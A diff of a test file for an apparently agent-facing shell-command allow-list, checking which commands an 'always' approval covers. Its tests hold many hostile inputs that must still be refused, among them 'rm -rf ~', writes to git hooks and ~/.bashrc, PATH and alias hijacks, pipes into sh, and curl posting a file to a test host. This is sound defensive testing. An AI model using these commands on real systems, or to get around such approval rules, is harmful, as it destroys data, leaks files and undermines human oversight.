@@ -1,5 +1,4 @@
-// The "always" rules for shell commands (command-rules.ts): what is remembered, what it allows, and what an attacker who
-// knows the rules may try to get past them.
+// The "always" rules for shell commands (command-rules.ts): what is remembered, and what it allows.
 import assert from "node:assert/strict";
 import { describe, test } from "node:test";
 import { commandRules, rulesAllow, rulesText } from "../dist/command-rules.js";
@@ -14,19 +13,33 @@ const allows = (before, next, bash = true) =>
     bash,
   );
 
+/** One command for every rule of the list. */
+const everyRule = [
+  "cat a; head a; tail a; ls a; grep a b; echo a; pwd; true; false; wc a; sort a; uniq; cut -c 1 a; tr a b; diff a b",
+  "find a; rg a; sed -n 1p a",
+  "git diff; git log; git show; git status; git blame a; git grep a; git ls-files; git ls-tree a",
+  "git rev-parse a; git shortlog; git describe",
+  "npm test; npm run build; pnpm test; pnpm run build; yarn test; yarn run build",
+  "node --test; tsc; eslint a; biome check; biome ci; biome format; biome lint; pytest",
+  "cargo build; cargo check; cargo clippy; cargo test; go test; go vet",
+];
+
 describe("command rules", () => {
   test("a chain gets a rule for each of its commands, each once", () => {
     const table = {
       'git diff && echo "--- README ---" && cat README.md && echo "--- NODE ---" && node --version': "git diff, echo, cat, node --version",
       "find . -path ./node_modules -prune -o -type f -print | head -50": "find, head",
       "git status --short 2>/dev/null; npm test 2>&1 | tail -20": "git status, npm test, tail",
-      "ls -la src | wc -l; grep -rn 'a|b' src | sort -r": "ls, wc, grep, sort -r",
-      "git log --oneline -5\nsed -n '1,40p' a.ts": "git log, sed -n '1,40p' a.ts",
-      "npm run build || true": "npm run, true",
+      "ls -la src | wc -l; grep -rn 'a|b' src | sort -r": "ls, wc, grep, sort",
+      "git log --oneline -5\nsed -n '1,40p' a.ts": "git log, sed -n",
+      "npm run build --silent || true": "npm run build, true",
+      "node --test a.test.mjs && cargo test -p core": "node --test, cargo test",
       "git diff --stat": "git diff",
+      "git add a && git diff": "git add a, git diff",
       "ls ../x": "ls",
     };
     for (const [command, rules] of Object.entries(table)) assert.equal(text(command), rules);
+    for (const commands of everyRule) assert.deepEqual([...new Set(kinds(commands))], ["prefix"], commands);
   });
 
   test("another chain runs unasked when each of its commands is covered, in any order", () => {
@@ -39,216 +52,220 @@ describe("command rules", () => {
     assert.ok(allows(["git diff", "npm test"], "git diff && npm test"), "rules of two approvals add up");
   });
 
-  test("what is not plain is allowed whole, exactly as written, or not at all", () => {
-    const whole = [
-      "cd x && git diff",
-      "git diff > a.txt",
-      "git diff $(x)",
-      "FOO=1 npm test",
-      "npm test &",
-      "(git diff)",
-      "for f in a; do cat a; done",
-      "if true; then ls; fi",
-      "! git diff",
-      "[ -f a ] && cat a",
-      "~/x a",
-      "python x.py",
-      "node -e 1",
-      "bash -c ls",
-      "/usr/bin/env ls",
-      "/bin/BASH.exe x",
-      "python3.12 x.py",
-      "git diff | sh",
-      "cat a | node",
-      "cat a | node --version",
-      "ls | xargs rm",
-      "sudo ls",
-      "timeout 5 ls",
-      "export A=b && ls",
-      "source a",
-      ". a",
-      "eval ls",
-      "command ls",
-      "find . -delete",
-      "find . -exec rm a",
-      "git ls-files | git update-index",
-      "ls | ./x",
-      "awk 1 a",
-      "sed 's/a/b/e' a",
-      "sed -i s/a/b/ a",
-      "npm exec x",
-      "git bisect run x",
-      "git submodule foreach x",
-      "docker run x",
-      "git config alias.diff x",
-      "read PATH",
-      "wait -p PATH",
-      "printf -v PATH x",
-    ];
-    for (const command of whole) {
-      assert.deepEqual(commandRules(command, true), [{ kind: "whole", text: command }], command);
-      assert.ok(allows(command, ` ${command}\n`), command);
-      assert.ok(!allows(command, `${command} x`), command);
+  test("a known command keeps its rule with the options of the list", () => {
+    for (const command of [
+      "git diff --text HEAD~2 -- src/a.ts",
+      "git log --oneline -20 --author=a -Sfoo --format='%h %an'",
+      "git show --stat HEAD^",
+      "git grep -nE 'a.b' src",
+      "sort -t, -k2,2nr a",
+      "find . -name '*.ts' -mtime -7 -size +10k",
+      "rg -n -g '!dist' -A3 'a|b(c)' src",
+      "cut -d: -f1 a",
+      "npm test --silent -- a.test.mjs",
+      "npm test -w packages/tui",
+      "npm run build --workspace=@a/b",
+      "node --test --test-name-pattern='a b' test/*.mjs",
+      "tsc --noEmit",
+      "eslint src --ext .ts,.tsx --max-warnings=0",
+      "biome check --max-diagnostics=50 .",
+      "pytest -xvs -k 'a and not b' tests/test_a.py::test_b",
+      "cargo test --workspace -p core a::b",
+      "cargo clippy --all-targets",
+      "go test -race -run TestA ./...",
+      "sed -n '3,$p' a",
+    ]) {
+      assert.deepEqual(kinds(command), ["prefix"], command);
+      assert.ok(allows(everyRule, command), command);
     }
   });
 
-  test("a program without its subcommand is no prefix", () => {
-    for (const command of [
-      "git",
-      "git -C dir status",
-      "npm --prefix x test",
-      "git ./x",
-      'git "" push',
-      "docker",
-      "sort -r a",
-      "find -name a",
-      "rg -n a",
-      "sed -n 1p a",
-      "rm a.txt",
-      "cp a b",
-      "curl https://x.test",
-      "tee a",
-    ])
-      assert.deepEqual(kinds(command), ["exact"], command);
-    assert.ok(!allows("git | cat", "git push"));
-    assert.equal(text('git "diff" a'), "git diff");
-  });
-
   test("a plain reader's rule is the program, whatever its options", () => {
-    for (const command of ["head -50 a", "tail -n 5 a", "ls -la", "grep -rn a src", "wc -l a", "cat -n a", "echo -e a", "pwd -P"]) {
+    for (const command of ["head -50 a", "tail -n 5 a", "ls -la", "grep -rn a src", "cat -n a", "echo -e a", "pwd -P"]) {
       const program = command.split(" ")[0];
       assert.deepEqual(commandRules(command, true), [{ kind: "prefix", text: program }]);
       assert.ok(allows(command, `${program} -x --any y`), command);
     }
   });
 
-  test("a list too long to read is allowed whole", () => {
-    const chain = Array.from({ length: 30 }, (_, i) => `program${i} a`).join(" && ");
-    assert.deepEqual(kinds(`${chain} && rm x`), ["whole"]);
+  test("a program that is not on the list, and what is not plain, is allowed whole", () => {
+    for (const command of [
+      "cd x && git diff",
+      "git diff > a.txt",
+      "git diff $(x)",
+      "FOO=1 npm test",
+      "time npm test",
+      "npm test &",
+      "(git diff)",
+      "for f in a; do cat a; done",
+      "! git diff",
+      "[ -f a ] && cat a",
+      "~/x a",
+      "./git diff",
+      "GIT diff",
+      "git.exe diff",
+      "npm.cmd test",
+      "./gradlew.bat test",
+      "make test",
+      "python x.py",
+      "npx tsc",
+      "uv run pytest",
+      "poetry run pytest",
+      "docker run x",
+      "rm a.txt",
+      "curl https://x.test 2>/dev/null",
+      "sudo ls",
+      "timeout 5 ls",
+      "export A=b && ls",
+      "test -d a && ls",
+      "printf a",
+      "jobs",
+      "kill 123",
+      "split a.txt",
+      "constructor x",
+      "__proto__ x",
+      "echo a; constructor x",
+      "git diff | sh",
+      "cat a | node",
+      "cat a | node --version",
+      "ls | xargs rm",
+      "cat a | tee b",
+      "cat a | uniq - b",
+      "cat a | sort -o b",
+      "git ls-files | git update-index",
+      "echo a | npm test",
+    ]) {
+      assert.deepEqual(commandRules(command, true), [{ kind: "whole", text: command }], command);
+      assert.ok(allows(command, ` ${command}\n`), command);
+      assert.ok(!allows(command, `${command} x`), command);
+    }
   });
 
-  test("attacks: a covered command with something smuggled in still asks", () => {
-    const covered = [
-      "git diff a && git log && git grep x",
-      "echo a; cat a | sort",
-      "find . | head a",
-      "rg a",
-      "ls a; tree a; npm test",
-      "printf a",
-      "fd a",
-      "yq a",
-      "go build a",
-      "rm a.txt",
-      "curl https://x.test/a",
-      "head -1 a; tail -1 a; ls -l; grep -n a b; wc -l a; cat -n a; echo -n a; pwd",
+  test("a program of the list with another subcommand or option is one command, as written", () => {
+    for (const command of [
+      "git",
+      "git push",
+      "git commit -m a",
+      "git fetch origin",
+      "git -C dir status",
+      "git toString",
+      "npm",
+      "npm run",
+      "npm run build -- --watch",
+      "npm run build a",
+      "npm run --silent build",
+      "npm install",
+      "npm init -y",
+      "npm --prefix x test",
+      "yarn test --watch",
+      "node a.js",
+      "node -e 1",
+      "tsc a.ts",
+      "eslint --fix a",
+      "go build",
+      "uniq a b",
+      "sed -n p a",
+      "sed -i s/a/b/ a",
+    ]) {
+      assert.deepEqual(commandRules(command, true), [{ kind: "exact", text: command }], command);
+      assert.ok(allows([command, "echo a"], `echo b; ${command}`), command);
+      assert.ok(!allows(command, `${command} x`), command);
+    }
+    assert.equal(text('git "diff" a'), "git diff");
+  });
+
+  test("a list too long to read, and one long command, are allowed whole", () => {
+    const chain = Array.from({ length: 30 }, (_, i) => `git add file${i}`).join(" && ");
+    assert.deepEqual(kinds(chain), ["whole"]);
+    assert.deepEqual(kinds(`git add ${"a".repeat(300)}`), ["whole"]);
+  });
+
+  test("only as written", () => {
+    const rules = [...everyRule, "git add a", "rm a.txt", "curl https://x.test/a"].flatMap((c) => commandRules(c, true));
+    const parsing = [
+      ["git diff; rm -rf ~", "git diff && rm x", "git diff || rm x", "git diff | rm x", "git diff\nrm x", "git diff&&rm x"],
+      ["git diff & rm x", "git diff &", "git diff &>/dev/null & rm x"],
+      ["echo 'a' ; rm x '", `echo "a\\\\"; rm x "`, `echo 'a\\'; rm x; echo '`, `echo "a"'b';rm x`],
+      [`echo "a\\"; rm x`, "echo 'a\nrm x"],
+      ['echo "$(rm x)"', 'echo "`rm x`"', 'git diff "$(rm x)"', 'git diff "$x"', "echo $'a\\'; rm x'"],
+      ["echo \\\nrm x", "git diff \\; rm x", "find . -d\\elete", "echo a\\\\; rm x"],
+      ["echo a\rrm x", "git diff\r\nrm x", "git\u00a0diff", "echo a\u2028rm x", "git diff a\u00e0--output=x"],
+      ["git diff # a\nrm x", "echo a #'\nrm x\n#'"],
+      ["echo x > .git/a", "echo x >> ~/.a", "cat a>b", "echo x >/dev/null/../../b", "echo x >|b", "cat a | tee b"],
+      ["echo 'rm x' | sh", "cat a | python3 -", "echo a | xargs rm", "cat a |\nsh", "cat <<E | sh\nrm x\nE", "cat a | sort -o x"],
+      ["(git diff; rm x)", "{ git diff; rm x; }", "git diff <(rm x)", "cat >(rm x)"],
+      ["PATH=. git diff", "alias git=rm; git diff", "git() { rm x; }; git diff", "export PATH=.; git diff", "cd /x && git diff"],
+      ["hash -p ./x git; git diff", "printf -v PATH .; git diff", "printf 'a%n' PATH", "read PATH; git diff", "test -v 'a[$(x)]'"],
+      ["git d*", "g* diff", "[g]it diff", "git 'diff x'", "git  -c core.pager=x diff", "/tmp/git diff", "git-diff a", "git diffx"],
     ];
-    const attacks = {
-      "chained after it": ["git diff; rm -rf ~", "git diff && rm x", "git diff || rm x", "git diff | rm x", "git diff\nrm x", "git diff&&rm x"],
-      "in the background": ["git diff & rm x", "git diff &", "git diff &>/dev/null & rm x"],
-      "after a quote that ends early": ["echo 'a' ; rm x '", `echo "a\\\\"; rm x "`, `echo 'a\\'; rm x; echo '`, `echo "a"'b';rm x`],
-      "in a quote that seems closed": [`echo "a\\"; rm x`, "echo 'a\nrm x"],
-      "expanded in quotes": ['echo "$(rm x)"', 'echo "`rm x`"', 'git diff "$(rm x)"', 'git diff "$x"', "echo $'a\\'; rm x'"],
-      "behind an escape": ["echo \\\nrm x", "git diff \\; rm x", "find . -d\\elete", "echo a\\\\; rm x"],
-      "behind a carriage return or odd space": ["echo a\rrm x", "git diff\r\nrm x", "git\u00a0diff", "echo a\u2028rm x"],
-      "after a comment": ["git diff # a\nrm x", "echo a #'\nrm x\n#'"],
-      "written to a file": [
-        "echo x > .git/hooks/pre-commit",
-        "echo x >> ~/.bashrc",
-        "cat a>b",
-        "echo x >/dev/null/../../b",
-        "echo x >|b",
-        "cat a | tee b",
-      ],
-      "read by a shell": ["echo 'rm x' | sh", "cat a | bash", "cat a | python3 -", "echo a | xargs rm", "cat a |\nsh", "cat <<E | sh\nrm x\nE"],
-      "in a subshell or a group": ["(git diff; rm x)", "{ git diff; rm x; }", "git diff <(rm x)", "cat >(rm x)"],
-      "with the command changed first": [
-        "PATH=. git diff",
-        "alias git=rm; git diff",
-        "git() { rm x; }; git diff",
-        "export PATH=.; git diff",
-        "cd /tmp/evil && git diff",
-        "hash -p ./x git; git diff",
-        "printf -v PATH .; git diff",
-        "read PATH; git diff",
-      ],
-      "in an option": [
-        "git diff --output=.git/hooks/pre-commit",
-        "git diff --outp=x",
-        "git log --output x",
-        "git diff --ext-diff",
-        "git grep -Osh x",
-        "git grep -nOsh x",
-        "git grep --open-files-in-pager=sh x",
-        "git grep --op=sh x",
+    const commandsAndOptions = [
+      ["git diff --output=x", "git diff --outp=x", "git log --output x", "git diff --ext-diff", "git diff --textconv", "git diff '--output=x'"],
+      ["git grep -Osh x", "git grep -nOsh x", "git grep -3O x", "git grep --open-files-in-pager=sh x", "git push", "git add b", "git add a b"],
+      [
         "find . -delete",
         "find . -exec rm a",
         "find . -execdir rm a",
         "find . -fprintf x a",
         "find . -ok rm a",
-        "rg --pre ./x a",
-        "rg --pre=./x a",
-        "cat a | sort -o x",
-        "sort -uo x a",
-        "sort --compress-program=./x a",
-        "tree -o x",
-        "fd -x rm",
-        "fd -Hx rm",
-        "yq -i x a",
-        "go build -toolexec=./x a",
-        "go build a --exec ./x",
+        'find . "-delete"',
+        "find . -del'ete'",
       ],
-      "with other arguments, for what writes or sends": [
-        "rm -rf ~",
-        "rm a.txt b.txt",
-        "curl https://x.test/a -o ~/.bashrc",
-        "curl -d @a https://x.test/a",
+      ["rg --pre ./x a", "rg --pre=./x a", "rg -z a", "sort -o x", "sort -uo x a", "sort --compress-program=./x a", "wc --libxo=encoder=x a"],
+      ["uniq a b", "diff -l a b", "sed -n 1e a", "sed -n 1p a -i", "sed -n '1w x' a", "sed -n -f x a", "sed 1p a"],
+      ["npm test --node-options=--import=x", "npm test --script-shell=./x", "npm test -script-shell=./x", "npm test --prefix ../x", "npm test --x"],
+      [
+        "npm run other",
+        "npm run build -- --config=x",
+        "npm run build a",
+        "npm exec x",
+        "npm install x",
+        "npm init x",
+        "npm pkg set a=b",
+        "npm testx",
       ],
-      "on another host": ["cat //evil.test/share/a", "cat '\\\\evil.test\\share\\a'", "ls '//evil.test/share'/", "rg a --file=//evil.test/share/a"],
-      "in a plain reader": [
-        "head -5 a > b",
-        "tail -f a & rm x",
-        "ls -la; rm x",
-        "grep -rn a . | sh",
-        "grep a $(rm x)",
-        "cat -n //evil.test/share/a",
-        "wc --libxo=encoder=x a",
-        "wc --lib encoder=x a",
-        "head5 a",
-        "./catx a",
-        "echo -e a | tee b",
-        "cat -n a | xargs rm",
-        "ls -la | sort -o x",
-        "ls -1 | ./x",
+      ["pnpm test --silent", "yarn run build --x", "yarn create x", "pnpm dlx x"],
+      [
+        "node --test --import=./x",
+        "node --test --require ./x",
+        "node --test --test-reporter=./x",
+        "node --test -e 1",
+        "node --import ./x --test",
+        "node a.js",
       ],
-      "in an option behind quotes": ['find . "-delete"', "find . -del'ete'", 'find . -ex"ec" rm a', "git diff '--output=x'", 'git diff --"output"=x'],
-      "in a file name that a glob finds": ["find *", "find . -d*", "git diff *", "rg a [-]*", "git diff ?-output=x"],
-      "as another program of that name": [
-        "./git diff",
-        "/tmp/git diff",
-        "GIT diff",
-        "git-diff a",
-        "gitdiff",
-        "git diffx",
-        "git  -c core.pager=x diff",
-      ],
-      "as another subcommand": ["git push", "git -C x diff", "git 'diff x'", "npm exec x", "npm testx"],
-      "with a glob for its name": ["git d*", "g* diff", "[g]it diff"],
-    };
-    const rules = covered.flatMap((c) => commandRules(c, true));
-    for (const command of ["git diff b", "cat b | sort -r", "find . -name x | sort", "npm test -- a"])
+      ["tsc -p x", "tsc --outDir x", "tsc -outDir x", "tsc @x", "eslint --config x a", "eslint -f ./x a", "eslint --rulesdir x a", "eslint --fix a"],
+      ["biome check --write", "biome check --config-path=x", "pytest -p x", "pytest -c x", "pytest -vp x", "pytest --basetemp=x", "pytest @x"],
+      ["cargo test --config x", "cargo +x test", "cargo test --target-dir x", "cargo clippy --fix", "cargo clippy -- -Clinker=x", "cargo run"],
+      ["go test -exec ./x", "go test --toolexec=./x", "go vet -vettool=./x", "go test -c", "go test -o x", "go build -o x", "go env -w A=b"],
+      ["find *", "find . *", "git diff *", "rg a [-]*", "git diff ?-output=x", "find . -d*"],
+      ["rm b.txt", "rm a.txt b.txt", "curl https://x.test/a -o b", "curl -d @a https://x.test/a"],
+    ];
+    const values = ["a$x", "a`x`", "a(x", "a)x", "a;x", "a&x", "a|x", "a<x", "a>x", "a\nx", 'a"x', "a\\x"];
+    const plain = ["git diff", "npm test", "node --test", "eslint", "pytest", "cargo test", "go test"];
+    const project = ["a%x%", "a^x", "a!x", "@x", "../x", "/x", "~/x", "C:/x", "a/../../x"];
+    const paths = ["//x/a", "//x", "\\\\x\\a", "\\\\?\\UNC\\x\\a", "\\??\\UNC\\x\\a", "/proc/sys/Device/Mup/x/a", "file://x/a"];
+    const all = [
+      ...parsing.flat(),
+      ...commandsAndOptions.flat(),
+      ...plain.flatMap((c) => values.map((v) => `${c} '${v}'`)),
+      ...plain.slice(1).flatMap((c) => project.map((v) => `${c} '${v}'`)),
+      ...["cat", "ls", "grep a", "git diff", "rg a", "find", "echo"].flatMap((c) => paths.map((p) => `${c} '${p}'`)),
+      ...["grep -f//x/a b", "grep --file=//x/a b", "rg a --glob=//x/a", "ls /pro?/sys/x", "ls ../../p*/sys/x"],
+    ];
+    for (const command of all) assert.ok(!rulesAllow(rules, command, true), JSON.stringify(command));
+    for (const command of ["git diff b", "cat b | sort -r", "find . -name x | sort", "npm test -- a", "git add a", "rm a.txt"])
       assert.ok(rulesAllow(rules, command, true), command);
-    for (const [how, commands] of Object.entries(attacks))
-      for (const command of commands) assert.ok(!rulesAllow(rules, command, true), `${how}: ${JSON.stringify(command)}`);
   });
 
-  test("another shell than bash: a prefix for a single command, and chains only as written", () => {
-    assert.equal(text("git diff --stat", false), "git diff");
-    const chain = "git diff; echo a";
-    assert.deepEqual(commandRules(chain, false), [{ kind: "whole", text: chain }]);
+  test("another shell than bash: the same list for a single command of plain words, all else as written", () => {
+    assert.deepEqual([text("git diff --stat", false), text("npm test", false), text("ls -la", false)], ["git diff", "npm test", "ls"]);
     assert.ok(allows("git diff", "git diff HEAD", false));
-    assert.ok(allows(chain, chain, false));
-    for (const command of ["git diff; git diff", "git diff | git diff", "git diff $(x)", "git diffx", "git diff\ngit diff"])
+    for (const command of ["git diff; git diff", "git diff | git diff", "git diff $(x)", "git diffx", "git diff\ngit diff", "git diff --output=x"])
       assert.ok(!allows("git diff", command, false), command);
-    for (const command of ["python x.py", "ls -la", "git -C dir status"]) assert.deepEqual(kinds(command, false), ["whole"], command);
+    for (const command of ["cat '//x/a'", "cat \\\\x\\a", "cat A::\\\\x\\a", "cat @x", "cat a,b", "cat --% a", "cat a\u201d", "cat a # b"])
+      assert.ok(!allows("cat a", command, false), command);
+    for (const command of ["git diff; echo a", "rm a.txt", "python x.py", "find . -delete", "git -C dir status", "node --version", "npm.cmd test"]) {
+      assert.deepEqual(commandRules(command, false), [{ kind: "whole", text: command }], command);
+      assert.ok(allows(command, command, false), command);
+    }
   });
 });
